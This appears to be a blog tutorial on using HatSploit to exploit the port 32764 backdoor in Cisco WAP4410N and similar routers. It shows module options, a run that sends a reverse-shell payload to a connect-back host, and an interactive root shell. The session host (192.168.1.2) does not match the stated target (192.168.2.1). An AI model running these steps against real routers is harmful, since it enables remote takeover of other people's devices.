@@ -1,0 +1,90 @@
+HatSploit is a powerful framework, so it has few modules for exploiting popular models of routers, and Cisco is not an exclusion. So, I just wrote this article to help understand that HatSploit can be used also for entering IoT devices like Cisco WAP4410N. So, some years ago security researchers found critical remote code execution vulnerability that can be reached by sending trigger request to backdoor, placed in these models of routers.
+
+Backdoor found in Cisco devices like Cisco WAP4410N and Linksys WAG200G. Also some few brands - Netgear DGN2000, OpenWAG200 and LevelOne WBR3460B. Backdoor is a simple listener on port `32764` that allows to disclosure credentials and execute commands on OS level. It is currently not known why the routers are listening on that port. Many have suggested that this is yet another way for someone to spy on people around the world, and while that is a possibility, it is not the only one.
+
+HatSploit has few exploits that triggers backdoor and extracts credentials or execute commands leading to payload execution.
+
+* `exploit/linux/multi/32764_code_execution` - Code execution/ Payload execution.
+* `exploit/linux/multi/32764_credentials_disclosure` - Credentials disclosure.
+
+## Practising
+
+First, we need to select this module in HatSploit and configure options.
+
+```
+(hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> show options
+ 
+Module Options (exploit/linux/multi/32764_code_execution):
+ 
+    Option     Value                             Required    Description                        
+    ------     -----                             --------    -----------                        
+    BLINDER    no                                no          Use Blinder instead of payload.    
+    LHOST      0.0.0.0                           yes         Local host to listen on.           
+    LPORT      8888                              yes         Local port to listen on.           
+    PAYLOAD    linux/mipsbe/shell_reverse_tcp    yes         Payload to use.                    
+    RHOST                                        yes         Remote host.                       
+ 
+ 
+Payload Options (linux/mipsbe/shell_reverse_tcp):
+ 
+    Option    Value            Required    Description           
+    ------    -----            --------    -----------           
+    CBHOST    192.168.2.110    yes         Connect-back host.    
+    CBPORT    8888             yes         Connect-back port.    
+ 
+(hsf: exploit: TCP 32764 Backdoor Remote Code Execution)>
+```
+
+The module has `linux/mipsbe/shell_reverse_tcp` payload pre-configured, so we do not need to set up it manually. Now we need to set our target, for me, it will be my home router - `192.168.2.1`.
+
+```
+(hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> set rhost 192.168.2.1
+[i] RHOST ==> 192.168.2.1
+(hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> run
+[*] Exploiting 192.168.2.1...
+[*] Sending payload stage...      
+[*] Listening on port 8888...
+[*] Executing payload...
+[*] Establishing connection...
+[+] Session 0 opened!
+(hsf: exploit: TCP 32764 Backdoor Remote Code Execution)>
+```
+
+Exploit completed and we got our session.
+
+```
+(hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> sessions -l
+ 
+Opened Sessions:
+ 
+    ID    Platform    Type     Host           Port    Latitude      Longitude    
+    --    --------    ----     ----           ----    --------      ---------    
+    0     linux       shell    192.168.1.2    8888    [redacted]    [redacted]  
+ 
+(hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> sessions -i 0
+[*] Interacting with session 0...
+[+] Interactive connection spawned!
+[i] Type commands below.
+
+ash -i
+ash: can't access tty; job control turned off
+
+
+BusyBox v1.1.0 (2010.04.12-03:58+0000) Built-in shell (ash)
+Enter 'help' for a list of built-in commands.
+
+[VAP0 @ wap797356]# ls /
+ls /
+var
+usr
+tmp
+sbin
+root
+proc
+lost+found
+lib
+etc
+dev
+bin
+[VAP0 @ wap797356]#
+```
